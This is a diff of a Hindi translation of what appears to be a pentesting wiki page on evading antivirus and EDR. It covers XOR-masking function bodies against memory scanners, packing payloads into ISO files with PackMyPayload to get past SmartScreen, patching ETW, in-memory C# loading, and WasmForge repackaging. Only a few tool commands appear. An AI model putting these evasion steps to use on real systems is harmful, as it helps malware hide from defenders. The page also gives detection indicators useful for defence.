+`X86AsmPrinter::emitFunctionBodyStart()` और `emitFunctionBodyEnd()` प्रति-फ़ंक्शन स्टब उत्सर्जित करते हैं, जबकि `emitEndOfAsmFile()` हैंडलर उत्सर्जित करता है। उत्सर्जन के विभिन्न चरणों में साझा किए गए प्रतीक प्रोलॉग ब्रांच को उसके बाद के एपिलॉग तक पहुँचने देते हैं; हाथ से उत्सर्जित निकट `je` के लिए, `0F 84` के बाद चार-बाइट MC एक्सप्रेशन `target - address_after_je` लिखें। हैंडलर के लिए कॉल और जंप को इसके बजाय `MCInst` ऑब्जेक्ट (`CALL64pcrel32` और `JMP_1`) के रूप में उत्सर्जित किया जा सकता है। जब किसी फ़ंक्शन का चयन न हुआ हो और उसमें कोई बदलाव न किया गया हो, तो पास को `false` लौटाना चाहिए; PoC इस पथ पर गलत तरीके से `true` लौटाता है।<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Metadata और pre-CRT initialization
+#### <span class="translation-source-anchor" id="metadata-and-pre-crt-initialization"></span>मेटाडेटा और CRT-पूर्व आरंभीकरण
 
-PoC, `.funcmeta` में एक XOR key और 16-byte records रखता है, जिनमें loader-relocated function pointer और runtime length होते हैं। हालाँकि C field `uint32_t` है, handler record के offset `+8` पर QWORD access करता है, जो length और उसकी padding को पढ़ता है, और records के बीच `0x10` आगे बढ़ता है। PE section names केवल आठ bytes के होते हैं, इसलिए runtime lookup को `.funcmet` दिखता है। एक external patcher executable `.stub` जोड़ता है, stub में पुराने entry-point RVA को सहेजता है, और `AddressOfEntryPoint` को redirect करता है; PIC stub, `gs:[0x60]` → `[PEB+0x10]` से image base प्राप्त करता है, पहले से imported `VirtualProtect` को resolve करने के लिए PE32+ imports को traverse करता है, और CRT से पहले चलता है।<sup>[[38]](#references)[[39]](#references)</sup>
+PoC एक XOR कुंजी और 16-बाइट रिकॉर्ड, जिनमें लोडर द्वारा रिलॉकेट किया गया फ़ंक्शन पॉइंटर तथा रनटाइम लंबाई होती है, `.funcmeta` में रखता है। हालाँकि C फ़ील्ड `uint32_t` है, हैंडलर रिकॉर्ड के ऑफ़सेट `+8` पर QWORD एक्सेस करता है, जिससे लंबाई और उसकी पैडिंग पढ़ी जाती है, और रिकॉर्ड के बीच `0x10` से आगे बढ़ता है। PE सेक्शन नाम केवल आठ बाइट के होते हैं, इसलिए रनटाइम लुकअप को `.funcmet` दिखाई देता है। एक बाहरी पैचर निष्पादन योग्य `.stub` जोड़ता है, पुराने एंट्री-पॉइंट RVA को स्टब में सहेजता है और `AddressOfEntryPoint` को रीडायरेक्ट करता है; PIC स्टब इमेज बेस `gs:[0x60]` → `[PEB+0x10]` से प्राप्त करता है, PE32+ इंपोर्ट्स में खोज करके पहले से इंपोर्ट किए गए `VirtualProtect` का पता लगाता है, और CRT से पहले चलता है।<sup>[[38]](#references)[[39]](#references)</sup>
 
-Initialization, `gs:[0xE8]` में sentinel set करता है और हर metadata function को call करता है। उसका हमेशा readable prologue, `gs:[0xF0]` में function start record करता है, sentinel का पता लगाता है और अभी-clear body को छोड़ देता है। इसके बाद epilogue `call handler` का उपयोग करता है; handler द्वारा 13 registers (`0x68` bytes) save करने के बाद, `[rsp+0x68]` पर return address transformed function का अंत होता है, इसलिए `end - start` को उसके metadata record में लिखा जा सकता है। सभी bodies को mask करने के बाद stub sentinel clear करता है और `ImageBase + original_entry_point_RVA` पर jump करता है।<sup>[[38]](#references)[[39]](#references)</sup>
+आरंभीकरण `gs:[0xE8]` में एक सेंटिनल सेट करता है और हर मेटाडेटा फ़ंक्शन को कॉल करता है। इसका हमेशा पढ़ा जा सकने वाला प्रोलॉग फ़ंक्शन का आरंभ `gs:[0xF0]` में दर्ज करता है, सेंटिनल का पता लगाता है और अभी तक अनडिकोड किए गए बॉडी को छोड़ देता है। इसके बाद एपिलॉग `call handler` का उपयोग करता है; हैंडलर के 13 रजिस्टर (`0x68` बाइट) सहेजने के बाद, `[rsp+0x68]` पर रिटर्न एड्रेस ट्रांसफ़ॉर्म किए गए फ़ंक्शन का अंत होता है, इसलिए `end - start` को उसके मेटाडेटा रिकॉर्ड में लिखा जा सकता है। सभी बॉडी को मास्क किए जाने के बाद स्टब सेंटिनल साफ़ करता है और `ImageBase + original_entry_point_RVA` पर जंप करता है।<sup>[[38]](#references)[[39]](#references)</sup>
 
-सामान्य call के दौरान, prologue body को decode करने के लिए उसी symmetric handler को call करता है। अंतिम path appended epilogue में आगे बढ़ता है, जबकि हर पहले का return सीधे साझा handler पर jump करता है। सामान्य epilogue भी `call` के बजाय `jmp handler` का उपयोग करता है, ताकि re-masking के बाद handler का `ret`, original caller का return address consume करे और function result को `RAX` में सुरक्षित रखे।<sup>[[38]](#references)[[39]](#references)</sup>
+सामान्य कॉल के दौरान, प्रोलॉग बॉडी को डिकोड करने के लिए उसी सिमेट्रिक हैंडलर को कॉल करता है। अंतिम पथ जोड़े गए एपिलॉग में चला जाता है, जबकि इससे पहले के हर रिटर्न सीधे साझा हैंडलर पर जंप करते हैं। सामान्य एपिलॉग भी `call` के बजाय `jmp handler` का उपयोग करता है, इसलिए री-मास्किंग के बाद हैंडलर का `ret` मूल कॉलर का रिटर्न एड्रेस लेता है और फ़ंक्शन का परिणाम `RAX` में बनाए रखता है।<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Masking primitive और analysis indicators
+#### <span class="translation-source-anchor" id="masking-primitive-and-analysis-indicators"></span>मास्किंग प्रिमिटिव और विश्लेषण संकेतक
 
-Handler मौजूदा record ढूँढ़ता है, fixed visible prologue (`इस build में 0x46` bytes) को छोड़ता है, बाकी हिस्से की protection `PAGE_EXECUTE_READWRITE` में बदलता है, उसे byte-by-byte low key byte के साथ XOR करता है, और फिर protection को `PAGE_EXECUTE_READ` पर सेट करता है। इसलिए वही loop entry पर decode और हर सामान्य exit पर encode करता है।<sup>[[38]](#references)[[39]](#references)</sup>
+हैंडलर मौजूदा रिकॉर्ड ढूँढ़ता है, निश्चित दिखाई देने वाले प्रोलॉग को छोड़ता है (इस बिल्ड में `0x46` बाइट), बाकी हिस्से की अनुमति `PAGE_EXECUTE_READWRITE` में बदलता है, उसे निम्न कुंजी बाइट से बाइट-दर-बाइट XOR करता है, फिर अनुमति `PAGE_EXECUTE_READ` पर सेट करता है। इसलिए वही लूप एंट्री पर डिकोड करता है और हर सामान्य एग्ज़िट पर एनकोड करता है।<sup>[[38]](#references)[[39]](#references)</sup>
 
-इस design के high-signal indicators में शामिल हैं:<sup>[[38]](#references)[[39]](#references)</sup>
+इस डिज़ाइन के उच्च-सिग्नल संकेतकों में शामिल हैं:<sup>[[38]](#references)[[39]](#references)</sup>
 
-- executable `.stub` के अंदर entry point और key के साथ relocated `.text` pointers रखने वाला `.funcmet` section;
-- pre-CRT PEB, import-table और section-table parsing, जिसके बाद हर metadata pointer के ज़रिए calls;
-- एक जैसे `call`/`pop` PIC prologues और कई return sites का एक handler पर redirect होना;
-- `gs:[0xE8]`, `gs:[0xF0]` और `gs:[0xF8]` पर writes, जिनके बाद बार-बार `VirtualProtect` transitions और image-backed executable pages में bytewise XOR writes होती हैं।
+- निष्पादन योग्य `.stub` के भीतर एंट्री पॉइंट और कुंजी तथा रिलॉकेट किए गए `.text` पॉइंटर रखने वाला `.funcmet` सेक्शन;
+- CRT-पूर्व PEB, इंपोर्ट-टेबल और सेक्शन-टेबल पार्सिंग, जिसके बाद हर मेटाडेटा पॉइंटर के ज़रिए कॉल;
+- एक जैसे `call`/`pop` PIC प्रोलॉग और एक ही हैंडलर पर रीडायरेक्ट किए गए अनेक रिटर्न साइट;
+- `gs:[0xE8]`, `gs:[0xF0]`, और `gs:[0xF8]` में लिखता है, इसके बाद बार-बार `VirtualProtect` ट्रांज़िशन और इमेज-समर्थित निष्पादन योग्य पेजों में बाइट-दर-बाइट XOR लेखन होता है।
 
-यह memory-scanner evasion है, cryptographic protection नहीं: patched file में original clear body अब भी मौजूद रहती है, और debugger में `VirtualProtect` या XOR loop पर break करके active function dump किया जा सकता है। Single-byte XOR, readable metadata और fixed `0x46` boundary के कारण offline recovery भी आसान हो जाती है।<sup>[[38]](#references)[[39]](#references)</sup>
+यह मेमोरी-स्कैनर से बचाव है, क्रिप्टोग्राफ़िक सुरक्षा नहीं: पैच की गई फ़ाइल में अब भी मूल स्पष्ट बॉडी मौजूद है, और डीबगर `VirtualProtect` या XOR लूप पर ब्रेक लगाकर सक्रिय फ़ंक्शन का डंप ले सकता है। सिंगल-बाइट XOR, पढ़ने योग्य मेटाडेटा और निश्चित `0x46` सीमा के कारण ऑफ़लाइन रिकवरी भी आसान हो जाती है।<sup>[[38]](#references)[[39]](#references)</sup>
 
 > [!WARNING]
-> PoC के TEB slots thread-local हैं, लेकिन modified code pages process-wide हैं। इसलिए concurrent या recursive entry के दौरान instructions फिर से toggle हो सकती हैं, जबकि कोई दूसरी invocation उन्हें execute कर रही हो; exceptions और nonlocal exits भी re-masking को bypass कर सकते हैं। एक robust implementation को transitions synchronize करने चाहिए, `lpflOldProtect` के ज़रिए लौटाई गई वास्तविक protection restore करनी चाहिए, hard-coded stub lengths से बचना चाहिए, x64 stack alignment के लिए `call` और `jmp` दोनों paths की जाँच करनी चाहिए, और executable bytes rewrite करने के बाद `FlushInstructionCache` call करना चाहिए। Microsoft स्पष्ट रूप से कहता है कि executable code modify होने पर instruction-cache coherency सुनिश्चित करने की ज़िम्मेदारी caller की है।<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
+> PoC के TEB स्लॉट थ्रेड-लोकल हैं, लेकिन संशोधित कोड पेज पूरे प्रोसेस में साझा होते हैं। इसलिए समवर्ती या रिकर्सिव एंट्री के दौरान एक इनवोकेशन के निष्पादन में रहते हुए निर्देशों की स्थिति फिर से टॉगल हो सकती है; अपवाद और नॉनलोकल एग्ज़िट भी री-मास्किंग को बायपास कर सकते हैं। एक मज़बूत कार्यान्वयन को ट्रांज़िशन सिंक्रोनाइज़ करने चाहिए, `lpflOldProtect` के ज़रिए वास्तव में लौटाई गई सुरक्षा बहाल करनी चाहिए, हार्ड-कोडेड स्टब लंबाइयों से बचना चाहिए, x64 स्टैक अलाइनमेंट के लिए `call` और `jmp` दोनों पथों का ऑडिट करना चाहिए, और निष्पादन योग्य बाइट्स को दोबारा लिखने के बाद `FlushInstructionCache` को कॉल करना चाहिए। Microsoft स्पष्ट रूप से निष्पादन योग्य कोड में बदलाव किए जाने पर इंस्ट्रक्शन-कैश समरूपता की ज़िम्मेदारी कॉलर पर डालता है।<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
 
-## SmartScreen और MoTW
+## <span class="translation-source-anchor" id="smartscreen--motw"></span>SmartScreen और MoTW
 
-हो सकता है कि आपने इंटरनेट से कुछ executables download करके चलाते समय यह screen देखी हो।
+इंटरनेट से कुछ निष्पादन योग्य फ़ाइलें डाउनलोड करके चलाते समय आपने शायद यह स्क्रीन देखी होगी।
 
-Microsoft Defender SmartScreen एक security mechanism है, जिसका उद्देश्य end user को संभावित रूप से malicious applications चलाने से बचाना है।
+Microsoft Defender SmartScreen एक सुरक्षा तंत्र है, जिसका उद्देश्य अंतिम उपयोगकर्ता को संभावित रूप से दुर्भावनापूर्ण ऐप्लिकेशन चलाने से बचाना है।
 
 <figure><img src="../images/image (664).png" alt=""><figcaption></figcaption></figure>
 
-SmartScreen मुख्य रूप से reputation-based approach पर काम करता है। इसका मतलब है कि कम download की जाने वाली applications SmartScreen को trigger करेंगी, जिससे end user को alert किया जाएगा और file चलाने से रोका जाएगा (हालाँकि More Info -> Run anyway पर click करके file फिर भी चलाई जा सकती है)।
+SmartScreen मुख्यतः प्रतिष्ठा-आधारित तरीके से काम करता है। इसका अर्थ है कि कम डाउनलोड किए जाने वाले ऐप्लिकेशन SmartScreen को सक्रिय कर देंगे, जिससे अंतिम उपयोगकर्ता को चेतावनी मिलेगी और वह फ़ाइल चला नहीं पाएगा (हालाँकि More Info -> Run anyway पर क्लिक करके फ़ाइल फिर भी चलाई जा सकती है)।
 
-**MoTW** (Mark of The Web), `Zone.Identifier` नाम वाला एक [NTFS Alternate Data Stream](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) है, जो इंटरनेट से files download करने पर अपने-आप बनता है और उसमें file के download source का URL भी होता है।
+**MoTW** (Mark of The Web) एक [NTFS Alternate Data Stream](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) है, जिसका नाम Zone.Identifier होता है। इंटरनेट से फ़ाइलें डाउनलोड करने पर यह अपने-आप बन जाता है और इसमें उस URL की जानकारी भी होती है जहाँ से फ़ाइल डाउनलोड की गई थी।
 
-<figure><img src="../images/image (237).png" alt=""><figcaption><p>इंटरनेट से download की गई file के लिए Zone.Identifier ADS की जाँच करना।</p></figcaption></figure>
+<figure><img src="../images/image (237).png" alt=""><figcaption><p>इंटरनेट से डाउनलोड की गई फ़ाइल के Zone.Identifier ADS की जाँच।</p></figcaption></figure>
 
 > [!TIP]
-> यह ध्यान रखना ज़रूरी है कि **trusted** signing certificate से sign किए गए executables **SmartScreen को trigger नहीं करेंगे**।
+> ध्यान दें कि **विश्वसनीय** साइनिंग प्रमाणपत्र से हस्ताक्षरित निष्पादन योग्य फ़ाइलें **SmartScreen को सक्रिय नहीं करेंगी**।
 
-अपने payloads को Mark of The Web से बचाने का एक बहुत प्रभावी तरीका उन्हें ISO जैसे किसी container में package करना है। ऐसा इसलिए होता है क्योंकि Mark-of-the-Web (MOTW) **non-NTFS** volumes पर लागू **नहीं** किया जा सकता।
+आपके पेलोड पर Mark of The Web लगने से रोकने का एक बेहद प्रभावी तरीका है, उन्हें ISO जैसे किसी कंटेनर में पैक करना। ऐसा इसलिए होता है क्योंकि Mark-of-the-Web (MOTW) **गैर-NTFS** वॉल्यूम पर लागू **नहीं** किया जा सकता।
 
 <figure><img src="../images/image (640).png" alt=""><figcaption></figcaption></figure>
 
-[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) एक ऐसा tool है जो Mark-of-the-Web से बचने के लिए payloads को output containers में package करता है।
+[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) एक ऐसा टूल है जो Mark-of-the-Web से बचने के लिए पेलोड को आउटपुट कंटेनरों में पैक करता है।
 
-उदाहरण उपयोग:
+उदाहरण के लिए उपयोग:
 
 ```bash
 PS C:\Tools\PackMyPayload> python .\PackMyPayload.py .\TotallyLegitApp.exe container.iso
@@ -573,51 +573,51 @@ Burning file onto ISO:
 [+] Generated file written to (size: 3420160): container.iso
 ```
 
-यह [PackMyPayload](https://github.com/mgeeky/PackMyPayload/) का उपयोग करके payloads को ISO files में पैकेज कर SmartScreen को bypass करने का demo है।
+यहाँ [PackMyPayload](https://github.com/mgeeky/PackMyPayload/) का उपयोग करके पेलोड को ISO फ़ाइलों में पैक करने के ज़रिए SmartScreen को बायपास करने का डेमो है।
 
 <figure><img src="../images/packmypayload_demo.gif" alt=""><figcaption></figcaption></figure>
 
 ## ETW
 
-Event Tracing for Windows (ETW), Windows में एक शक्तिशाली logging mechanism है, जो applications और system components को **events log** करने देता है। हालाँकि, security products इसका उपयोग malicious activities को monitor और detect करने के लिए भी कर सकते हैं।
+Event Tracing for Windows (ETW), Windows में एक शक्तिशाली लॉगिंग तंत्र है, जो ऐप्लिकेशन और सिस्टम घटकों को **इवेंट लॉग करने** देता है। हालाँकि, सुरक्षा उत्पाद इसका उपयोग दुर्भावनापूर्ण गतिविधियों पर नज़र रखने और उनका पता लगाने के लिए भी कर सकते हैं।
 
-AMSI को disable (bypass) करने की तरह, user space process के **`EtwEventWrite`** function को बिना कोई event log किए तुरंत return कराने का तरीका भी संभव है। इसके लिए memory में function को patch करके उसे तुरंत return कराया जाता है, जिससे उस process के लिए ETW logging प्रभावी रूप से disable हो जाती है।
+AMSI को निष्क्रिय (बायपास) करने की तरह ही, यूज़र-स्पेस प्रोसेस के **`EtwEventWrite`** फ़ंक्शन को बिना कोई इवेंट लॉग किए तुरंत लौटाया जा सकता है। इसके लिए फ़ंक्शन को मेमोरी में पैच करके तुरंत लौटाया जाता है, जिससे उस प्रोसेस के लिए ETW लॉगिंग प्रभावी रूप से निष्क्रिय हो जाती है।
 
-इस बारे में अधिक जानकारी **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) और [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)** पर मिल सकती है।<sup>[[33]](#references)[[34]](#references)</sup>
+आपको **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) और [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)** में अधिक जानकारी मिल सकती है।<sup>[[33]](#references)[[34]](#references)</sup>
 
 
-## C# Assembly Reflection
+## <span class="translation-source-anchor" id="c-assembly-reflection"></span>C# असेंबली रिफ्लेक्शन
 
-C# binaries को memory में load करने का तरीका लंबे समय से जाना जाता है और AV की पकड़ में आए बिना अपने post-exploitation tools चलाने का यह अब भी एक बेहतरीन तरीका है।
+C# बाइनरी को मेमोरी में लोड करने का तरीका काफ़ी समय से जाना जाता है, और AV की पकड़ में आए बिना पोस्ट-एक्सप्लॉइटेशन टूल चलाने का यह अब भी एक बहुत अच्छा तरीका है।
 
-चूँकि payload सीधे memory में load होगा और disk को नहीं छुएगा, इसलिए हमें केवल पूरे process के लिए AMSI patch करने की चिंता करनी होगी।
+चूँकि पेलोड डिस्क को छुए बिना सीधे मेमोरी में लोड होगा, इसलिए हमें पूरी प्रक्रिया के लिए केवल AMSI को पैच करने की चिंता करनी होगी।
 
-ज़्यादातर C2 frameworks (sliver, Covenant, metasploit, CobaltStrike, Havoc, आदि) पहले से ही C# assemblies को सीधे memory में execute करने की सुविधा देते हैं, लेकिन ऐसा करने के अलग-अलग तरीके हैं:
+ज़्यादातर C2 फ़्रेमवर्क (sliver, Covenant, metasploit, CobaltStrike, Havoc आदि) पहले से ही C# असेंबली को सीधे मेमोरी में निष्पादित करने की सुविधा देते हैं, लेकिन ऐसा करने के अलग-अलग तरीके हैं:
 
-- **Fork\&Run**
+- **फ़ोर्क\&रन**
 
-इसमें **एक नया sacrificial process शुरू करना**, अपने post-exploitation malicious code को उस नए process में inject करना, उसे execute करना और काम पूरा होने पर नए process को kill करना शामिल है। इस तरीके के फायदे और नुकसान दोनों हैं। Fork and run तरीके का फायदा यह है कि execution हमारे Beacon implant process के **बाहर** होता है। इसका मतलब है कि अगर post-exploitation action के दौरान कुछ गलत हो जाए या पकड़ में आ जाए, तो हमारे **implant के बचने की संभावना काफी अधिक होती है।** इसका नुकसान यह है कि **Behavioural Detections** की पकड़ में आने की **संभावना अधिक होती है।**
+इसमें **एक नया बलिदानी प्रोसेस शुरू करना**, अपने पोस्ट-एक्सप्लॉइटेशन के दुर्भावनापूर्ण कोड को उस नए प्रोसेस में इंजेक्ट करना, उसे निष्पादित करना और काम पूरा होने पर नए प्रोसेस को बंद करना शामिल है। इसके फ़ायदे और नुकसान, दोनों हैं। फ़ोर्क एंड रन तरीके का फ़ायदा यह है कि निष्पादन हमारे Beacon इम्प्लांट प्रोसेस के **बाहर** होता है। इसका मतलब है कि अगर हमारी पोस्ट-एक्सप्लॉइटेशन कार्रवाई में कुछ गड़बड़ हो जाए या वह पकड़ ली जाए, तो हमारे **इम्प्लांट के सुरक्षित बचे रहने की संभावना** **काफ़ी ज़्यादा होती है।** नुकसान यह है कि **व्यवहार-आधारित पहचान** द्वारा पकड़े जाने की **संभावना ज़्यादा** होती है।
 
 <figure><img src="../images/image (215).png" alt=""><figcaption></figcaption></figure>
 
-- **Inline**
+- **इनलाइन**
 
-इसमें post-exploitation malicious code को **अपने ही process में** inject किया जाता है। इस तरह, आप नया process बनाने और उसे AV से scan करवाने से बच सकते हैं। लेकिन इसका नुकसान यह है कि अगर payload execute करते समय कुछ गलत हो जाए, तो **अपना beacon खोने की संभावना काफी अधिक होती है**, क्योंकि वह crash हो सकता है।
+इसमें पोस्ट-एक्सप्लॉइटेशन के दुर्भावनापूर्ण कोड को **उसके अपने प्रोसेस में** इंजेक्ट किया जाता है। इस तरह, आप नया प्रोसेस बनाने और उसे AV से स्कैन करवाने से बच सकते हैं, लेकिन नुकसान यह है कि अगर आपके पेलोड के निष्पादन में कुछ गड़बड़ हो जाए, तो क्रैश होने की वजह से **आपका Beacon खोने** की **काफ़ी ज़्यादा संभावना** होती है।
 
 <figure><img src="../images/image (1136).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> अगर आप C# Assembly loading के बारे में और पढ़ना चाहते हैं, तो यह article [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) और उनका InlineExecute-Assembly BOF ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly)) देखें।
+> अगर आप C# असेंबली लोड करने के बारे में और पढ़ना चाहते हैं, तो कृपया यह लेख देखें [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) और उनका InlineExecute-Assembly BOF ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
 
-आप **PowerShell से** C# Assemblies भी load कर सकते हैं। [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) और [S3cur3th1sSh1t's video](https://www.youtube.com/watch?v=oe11Q-3Akuk) देखें।
+आप PowerShell **से भी** C# असेंबली लोड कर सकते हैं; [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) और [S3cur3th1sSh1t का वीडियो](https://www.youtube.com/watch?v=oe11Q-3Akuk) देखें।
 
-## NativeAOT WebAssembly repackaging of .NET tools (WasmForge)
+## <span class="translation-source-anchor" id="nativeaot-webassembly-repackaging-of-net-tools-wasmforge"></span>.NET टूल का NativeAOT WebAssembly रीपैकेजिंग (WasmForge)
 
-सामान्य `execute-assembly` techniques में पहचानने योग्य MSIL बना रहता है और अंततः CLR initialize होता है। **WasmForge** इसके बजाय execution substrate को बदलता है: यह C# project को experimental NativeAOT-LLVM WASI target पर migrate करता है, उसे पहले से WebAssembly में compile करता है और उस module को Wazero-आधारित Windows PE host में embed करता है। परिणामी process को target के CLR, JIT या `dotnet` host की ज़रूरत नहीं होती, इसलिए केवल managed assembly names, CLR loading, AMSI या .NET ETW पर आधारित rules की सीधी दृश्यता नहीं रहती। यह evasion/packaging technique है, privilege boundary bypass नहीं—guest के पास मूल tool की permissions और OS पर दिखने वाला वही behavior रहता है।<sup>[[44]](#references)[[45]](#references)</sup>
+सामान्य `execute-assembly` तकनीकें पहचानने योग्य MSIL बनाए रखती हैं और अंततः CLR को शुरू करती हैं। **WasmForge** इसके बजाय निष्पादन का आधार बदलता है: यह C# प्रोजेक्ट को प्रयोगात्मक NativeAOT-LLVM WASI लक्ष्य पर माइग्रेट करता है, इसे पहले से WebAssembly में कंपाइल करता है और उस मॉड्यूल को Wazero-आधारित Windows PE होस्ट में एम्बेड करता है। इस परिणामी प्रोसेस को लक्ष्य सिस्टम के CLR, JIT या `dotnet` होस्ट की ज़रूरत नहीं होती, इसलिए केवल प्रबंधित असेंबली के नामों, CLR लोडिंग, AMSI या .NET ETW पर आधारित नियमों की सीधी दृश्यता समाप्त हो जाती है। यह बचाव/पैकेजिंग तकनीक है, विशेषाधिकार-सीमा को दरकिनार करने का तरीका नहीं—गेस्ट के पास मूल टूल की अनुमतियाँ और OS पर दिखने वाला व्यवहार ही रहता है।<sup>[[44]](#references)[[45]](#references)</sup>
 
-### C# project बनाना
+### <span class="translation-source-anchor" id="building-a-c-project"></span>C# प्रोजेक्ट बनाना
 
-अनुशंसित build path project का Docker environment है, क्योंकि इसमें .NET 10 SDK, NativeAOT-LLVM workload, WASI SDK 24.0, linker और signing dependencies शामिल हैं। `.csproj` अपने-आप detect हो जाता है; one-shot build migration, compatibility patching, WASM compilation, PE forging और signing करता है।<sup>[[45]](#references)</sup>
+बिल्ड का अनुशंसित तरीका प्रोजेक्ट का Docker परिवेश है, क्योंकि इसमें .NET 10 SDK, NativeAOT-LLVM वर्कलोड, WASI SDK 24.0, लिंकर और साइनिंग की निर्भरताएँ शामिल हैं। `.csproj` का स्वतः पता लगाया जाता है; एक ही चरण में होने वाला बिल्ड माइग्रेशन, संगतता पैचिंग, WASM कंपाइलेशन, PE फ़ोर्जिंग और साइनिंग करता है।<sup>[[45]](#references)</sup>
 
 ```bash
 # From the WasmForge repository
@@ -629,18 +629,18 @@ GOOS=windows GOARCH=amd64 ./wasmforge build --win32-apis \
   -o seatbelt.exe /path/to/Seatbelt/Seatbelt/
 ```
 
-समस्या निवारण या जनरेट किए गए कोड की समीक्षा के लिए, प्रक्रिया को `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm`, और अंत में `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>` में बाँटें। बिल्ड इमेज `wasm-component-ld` wrapper का भी उपयोग करती है, ताकि WASI Preview 2 component encoding से बचा जा सके और embedded runtime द्वारा अपेक्षित plain module बनाया जा सके।<sup>[[44]](#references)[[45]](#references)</sup>
+समस्या निवारण या जनरेट किए गए कोड की समीक्षा के लिए, प्रक्रिया को `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` और अंत में `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>` में बाँटें। बिल्ड इमेज में `wasm-component-ld` रैपर भी इस्तेमाल होता है, ताकि WASI Preview 2 की कंपोनेंट एन्कोडिंग से बचा जा सके और एम्बेडेड रनटाइम के लिए अपेक्षित सादा मॉड्यूल तैयार हो।<sup>[[44]](#references)[[45]](#references)</sup>
 
-### wasm32 C# को x64 Win32 से जोड़ना
+### <span class="translation-source-anchor" id="bridging-wasm32-c-to-x64-win32"></span>wasm32 C# को x64 Win32 से जोड़ना
 
-यह पारदर्शी recompile नहीं है। NativeAOT-WASI में Windows-उन्मुख BCL सुविधाएँ उपलब्ध नहीं हैं या वे बदल जाती हैं, और wasm32 guest सामान्यतः चार-बाइट pointer slots आवंटित करता है, जबकि x64 APIs आठ-बाइट pointers लौटा सकती हैं। WasmForge इन दोनों समस्याओं को निम्नलिखित generated layers से हल करता है:<sup>[[44]](#references)</sup>
+यह पारदर्शी री-कंपाइलेशन नहीं है। NativeAOT-WASI में Windows-केंद्रित BCL सुविधाएँ उपलब्ध नहीं हैं या वे बदल जाती हैं, और wasm32 गेस्ट आम तौर पर चार-बाइट वाले पॉइंटर स्लॉट आवंटित करता है, जबकि x64 API आठ-बाइट वाले पॉइंटर लौटा सकते हैं। WasmForge इन दोनों समस्याओं का समाधान निम्नलिखित जनरेट की गई परतों से करता है:<sup>[[44]](#references)</sup>
 
-1. एक source patcher AOT-विशिष्ट semantic differences को ठीक करता है और unsupported registry, pipes, WMI, identity, directory-service, file-version, LSA और इसी तरह की calls को `Wf*` helpers की ओर redirect करता है।
-2. एक P/Invoke scanner NativeAOT `DirectPInvoke` mappings जनरेट करता है, ताकि `[DllImport]` calls guest के अंदर घोषित DLL को dynamically load करने के बजाय linked C bridge symbols से bind हों।
-3. Host-bound pointers के लिए C# में `ulong` और C में `uint64_t` का उपयोग होता है। एक generic dispatcher call को host के Win32 handler तक पहुँचाता है; `out8_mask` वास्तविक आठ-बाइट output slots को चिह्नित करता है, जिनके upper halves को बनाए रखना ज़रूरी है। बिना चिह्न वाले wasm32-आकार के outputs में snapshot/restore protection का उपयोग होता है, ताकि x64 write पास के चार bytes को corrupt न कर सके।
-4. Dedicated host bridges उन operations को संभालते हैं जो generic syscall dispatch में फिट नहीं होते, जैसे LSA ticket-cache access, structured results वाले Kerberos/BCrypt operations, TCP KDC traffic और LDAP queries।
+1. एक सोर्स पैचर AOT-विशिष्ट अर्थगत भिन्नताओं को ठीक करता है और असमर्थित रजिस्ट्री, पाइप, WMI, पहचान, डायरेक्टरी-सर्विस, फ़ाइल-वर्ज़न, LSA और इसी तरह की कॉल को `Wf*` हेल्पर की ओर रीडायरेक्ट करता है।
+2. एक P/Invoke स्कैनर NativeAOT `DirectPInvoke` मैपिंग जारी करता है, ताकि `[DllImport]` कॉल घोषित DLL को गेस्ट के भीतर डायनामिक रूप से लोड करने के बजाय लिंक किए गए C ब्रिज सिंबल से बाइंड हों।
+3. होस्ट-बाउंड पॉइंटर C# में `ulong` और C में `uint64_t` का उपयोग करते हैं। एक सामान्य डिस्पैचर कॉल को होस्ट के Win32 हैंडलर तक पहुँचाता है; `out8_mask` उन वास्तविक आठ-बाइट आउटपुट स्लॉट को चिह्नित करता है जिनके ऊपरी आधे हिस्सों को बनाए रखना ज़रूरी है। बिना चिह्नित wasm32-आकार वाले आउटपुट के लिए स्नैपशॉट/रिस्टोर सुरक्षा का उपयोग किया जाता है, ताकि x64 राइट आस-पास के चार बाइट को दूषित न कर सके।
+4. समर्पित होस्ट ब्रिज उन कार्रवाइयों को संभालते हैं जो सामान्य सिस्टम-कॉल डिस्पैच में नहीं आतीं, जैसे LSA टिकट-कैश तक पहुँच, संरचित परिणामों वाले Kerberos/BCrypt ऑपरेशन, TCP KDC ट्रैफ़िक और LDAP क्वेरी।
 
-उदाहरण के लिए, `version.dll!VerQueryValueW` का एक wrapper चार host addresses पास करता है और bits 2 और 3 (`0xC`) सेट करता है, क्योंकि value pointer और length आठ-बाइट output slots होते हैं। Wrapper स्वयं generic रहता है और DLL name, export name, arguments और mask को `wf_call_v2` तक पहुँचाता है; host pointer translation करके native API को invoke करता है।<sup>[[44]](#references)</sup>
